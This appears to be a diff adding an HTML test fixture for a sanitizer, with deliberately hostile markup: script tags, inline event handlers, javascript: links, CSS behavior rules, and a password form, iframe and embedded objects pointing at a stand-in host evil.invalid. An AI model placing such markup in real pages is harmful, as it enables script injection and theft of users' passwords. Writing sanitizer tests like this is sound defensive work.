@@ -1,0 +1,6 @@
+<html><body><p>Before</p><script>document.body.style.background="red";alert(1)</script>
+<form action="https://evil.invalid/steal" method="post"><input name="pw" type="password"><button type="submit">Sign in</button></form>
+<iframe src="https://evil.invalid/frame" width="300" height="100"></iframe>
+<img src="x" onerror="document.title='pwned'"><a href="javascript:alert(2)" onclick="alert(3)">js link</a>
+<object data="https://evil.invalid/o.swf"></object><embed src="https://evil.invalid/e.swf">
+<p style="behavior:url(x)">After (visible if sanitizer kept the text)</p><a href="https://example.com/ok">safe link</a></body></html>
